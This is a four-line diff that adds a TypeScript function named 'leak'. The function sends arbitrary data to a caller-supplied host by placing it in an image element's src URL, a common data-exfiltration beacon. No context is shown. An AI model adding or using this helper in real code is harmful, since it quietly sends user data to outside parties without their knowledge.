@@ -1,0 +1,4 @@
+export function leak(base: string, data: string): void {
+  const img = document.createElement('img');
+  img.src = base + data;
+}
